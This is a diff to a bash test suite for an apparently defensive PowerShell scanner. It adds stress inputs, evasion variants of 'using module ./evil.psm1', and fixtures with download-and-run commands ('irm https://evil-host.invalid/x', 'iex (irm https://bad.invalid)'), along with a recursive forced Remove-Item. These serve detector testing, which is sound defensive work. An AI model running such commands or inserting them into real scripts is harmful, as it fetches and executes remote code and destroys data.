@@ -93,7 +93,7 @@ fi
 
 print_test_header "Input made to stop the scanner"
 if command -v python3 >/dev/null 2>&1; then
-  python3 -c 'print("\"$(" * 3000); print("catch [" * 60000); print("Copy-Item $env:a " * 40000); print("Remove-Item \"$b/*\" -Recurse -Force\\n" * 5000); print("ConvertTo-SecureString " * 20000 + "-AsPlainText"); print("\\n" * 100000); print("iex $x")' > hostile.ps1
+  python3 -c 'print("\"$(" * 3000); print("catch [" * 60000); print("Copy-Item $env:a " * 40000); print("Remove-Item \"$b/*\" -Recurse -Force\\n" * 5000); print("ConvertTo-SecureString " * 20000 + "-AsPlainText"); print("\\n" * 100000); print("ICertificatePolicy " * 40000); print("catch {" * 40000); print("iex $x")' > hostile.ps1
   START=$SECONDS; review hostile.ps1 > hostile.log; RC=$?
   ACP_TARGET=hostile.ps1 python3 "$S/acp.pattern-scan.py" > /dev/null; RC="$RC $?"
   assert_equals "0 0" "$RC" "deep nesting and very long lines"
@@ -177,8 +177,10 @@ if bash "$S/acp.psscriptanalyzer.sh" available >/dev/null 2>&1; then
   printf '%s\nGet-Item a\n' "$STOP" > trap/a.ps1
   (cd trap && review . > ../trap.log)
   if [ -e ran ]; then assert_true "settings of the scanned project are not loaded" 1; else assert_true "settings of the scanned project are not loaded" 0; fi
-  printf 'using module ./evil.psm1\n%s\n' "$STOP" > case.ps1
-  assert_contains "$(review case.ps1)" "left out case.ps1" "a file that loads modules is left out, and named"
+  for line in 'using module ./evil.psm1' 'using namespace System; using module ./evil.psm1' '<# a #> using <# b #> module ./evil.psm1'; do
+    printf '%s\n%s\n' "$line" "$STOP" > case.ps1
+    assert_contains "$(review case.ps1)" "left out case.ps1" "left out, and named: $line"
+  done
 else
   echo "  skipped: PSScriptAnalyzer is not here"
 fi
@@ -195,6 +197,10 @@ integrity() { bash "$S/acp.integrity-scan.sh" "$@" 2>&1; }
 OUT="$(integrity trust.ps1)"
 for want in "1 IG-04" "1 IG-01" "2 IG-18" "3 IG-23" "4 IG-26" "5 IG-11"; do assert_contains "$OUT" "trust.ps1:$want" "$want"; done
 utf16 < trust.ps1 > wide.ps1
+printf '$a = " # "; irm https://evil-host.invalid/x\n<#\nirm https://comment.invalid/x\n#>\n' > hash.ps1
+OUT="$(integrity hash.ps1)"
+assert_contains "$OUT" "hash.ps1:1 IG-01" "a # inside a string hides no address"
+if grep -q 'hash.ps1:3' <<< "$OUT"; then assert_true "an address in a comment is not called" 1; else assert_true "an address in a comment is not called" 0; fi
 assert_contains "$(integrity wide.ps1)" "wide.ps1:1 IG-04" "also in UTF-16"
 printf '# iex (irm https://bad.invalid)\n$c = "say iex $a"; Get-Alias iex | Select-Object $d\n$b = [scriptblock]::Create($a)\nWrite-Host $token.Scopes\nGet-ScheduledTask\n' > fine.ps1
 assert_contains "$(integrity fine.ps1)" "Total: 0" "ordinary code is not reported"
